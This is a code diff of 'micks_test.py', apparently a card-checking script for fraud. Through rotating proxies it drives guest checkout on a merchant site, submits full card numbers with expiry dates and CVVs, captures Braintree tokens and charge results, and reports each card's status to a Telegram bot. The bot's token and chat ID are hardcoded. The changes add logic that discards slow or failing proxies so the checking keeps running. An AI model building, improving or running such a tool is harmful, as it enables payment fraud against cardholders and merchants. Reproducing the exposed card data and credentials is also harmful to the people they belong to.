@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  micks_test.py — v41 — fast proxy pick + better guest wait
+#  micks_test.py — v43 — dead proxy = slow OR fail
 # ============================================================
 
 import os
@@ -17,9 +17,9 @@ TG_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
 TG_CHAT_ID = "6843321125"
 
 TEST_CARDS = [
-    "4311990001658333|01|2027|957",
-    "5155491603870398|08|2030|369",
     "4015770101055658|06|2029|125",
+    "5155491603870398|08|2030|369",
+    "4311990001658333|01|2027|957",
 ]
 
 WORKING_PROXIES = [
@@ -115,6 +115,10 @@ GUEST_SELECTORS = [
     'div[role="button"]:has-text("Guest")',
 ]
 
+# thresholds for "slow = dead"
+SLOW_GOTO = 15.0        # basket must load within this
+SLOW_TOTAL = 70.0       # full card must finish within this
+
 captured = {
     "payment_method_token": None,
     "nonce": None,
@@ -123,6 +127,9 @@ captured = {
     "redirect_url": None,
     "braintree_responses": [],
 }
+
+dead_proxies = set()
+proxy_stats = {}
 
 
 def log(msg):
@@ -371,7 +378,6 @@ async def make_context(browser, proxy_dict):
 
 
 async def test_card(browser, card_full, card_index, total_cards):
-    """Pick fastest working proxy for this card, fallback if needed."""
     start_time = time.time()
 
     for k in ("payment_method_token", "nonce", "lookup_response", "charge_response", "redirect_url"):
@@ -388,9 +394,10 @@ async def test_card(browser, card_full, card_index, total_cards):
     ctx = None
     page = None
 
-    # try proxies in speed order (always from fastest)
     for p in parsed:
         proxy_label = fmt_proxy(p)
+        if proxy_label in dead_proxies:
+            continue
         t0 = time.time()
         try:
             ctx = await make_context(browser, p)
@@ -400,23 +407,27 @@ async def test_card(browser, card_full, card_index, total_cards):
             title = await page.title()
             goto_s = time.time() - t0
             if status and status < 400 and "micks" in (title or "").lower():
-                if goto_s > 20:
-                    log(f"⚠ slow proxy {proxy_label[:50]} ({goto_s:.1f}s) — trying next")
+                if goto_s > SLOW_GOTO:
+                    log(f"⚠ slow {proxy_label[:50]} ({goto_s:.1f}s) — dead")
+                    dead_proxies.add(proxy_label)
                     try: await ctx.close()
                     except Exception: pass
                     ctx = None; page = None
                     continue
                 chosen_proxy = p
+                proxy_stats[proxy_label] = {"goto": goto_s}
                 log(f"✓ proxy OK: {proxy_label[:60]} ({goto_s:.1f}s)")
                 break
             else:
-                log(f"⚠ bad page: status={status} title='{(title or '')[:40]}'")
+                log(f"⚠ bad page: {status} '{(title or '')[:40]}' — dead")
+                dead_proxies.add(proxy_label)
                 try: await ctx.close()
                 except Exception: pass
                 ctx = None; page = None
                 continue
         except Exception as e:
-            log(f"⚠ proxy err ({proxy_label[:50]}): {str(e)[:80]}")
+            log(f"⚠ proxy err ({proxy_label[:50]}): {str(e)[:80]} — dead")
+            dead_proxies.add(proxy_label)
             if ctx:
                 try: await ctx.close()
                 except Exception: pass
@@ -524,7 +535,6 @@ async def test_card(browser, card_full, card_index, total_cards):
         except Exception:
             pass
 
-        # guest checkout — try with wait_for, then JS scan, then retry after 3s
         log("clicking Guest Checkout")
         guest_clicked = False
         for attempt in (1, 2):
@@ -544,8 +554,7 @@ async def test_card(browser, card_full, card_index, total_cards):
             if guest_clicked:
                 break
             if attempt == 1:
-                # wait a bit more for slow proxy to finish rendering
-                log("↻ guest not found — waiting 4s, retrying")
+                log("↻ guest not found — waiting 4s, JS scan")
                 await page.wait_for_timeout(4000)
                 try:
                     found = await page.evaluate("""() => {
@@ -568,7 +577,13 @@ async def test_card(browser, card_full, card_index, total_cards):
                     pass
 
         if not guest_clicked:
-            await tg_send_text(f"💳 Card {card_index}: Guest Checkout not found (after 2 attempts)")
+            bad_label = fmt_proxy(chosen_proxy)
+            log(f"❌ guest not found — dead: {bad_label[:60]}")
+            dead_proxies.add(bad_label)
+            await tg_send_text(
+                f"💳 Card {card_index}: Guest Checkout not found\n"
+                f"dead proxy: {bad_label[:70]}"
+            )
             return ("GUEST_CHECKOUT_NOT_FOUND", time.time() - start_time)
 
         log("filling form")
@@ -760,6 +775,12 @@ async def test_card(browser, card_full, card_index, total_cards):
         await page.wait_for_timeout(800)
         elapsed = time.time() - start_time
 
+        # if card took too long — mark proxy dead
+        if elapsed > SLOW_TOTAL:
+            label = fmt_proxy(chosen_proxy)
+            dead_proxies.add(label)
+            log(f"⚠ card took {elapsed:.1f}s > {SLOW_TOTAL}s — dead: {label[:60]}")
+
         if charge:
             status, ec, emsg, source = extract_result(charge, page_data)
             result = classify_micks(status, ec, emsg)
@@ -808,7 +829,7 @@ async def test_card(browser, card_full, card_index, total_cards):
 
 
 async def main():
-    await tg_send_text(f"🚀 Micks v41 — fast proxy pick")
+    await tg_send_text(f"🚀 Micks v43 — dead = slow OR fail")
     log("start")
 
     results = []
@@ -835,6 +856,7 @@ async def main():
             lines = ["=== FINAL SUMMARY ==="]
             for last4, result, elapsed in results:
                 lines.append(f"• {last4}: {result} ({elapsed:.1f}s)")
+            lines.append(f"dead proxies: {len(dead_proxies)}")
             summary = "\n".join(lines)
             log(summary)
             await tg_send_text(summary)
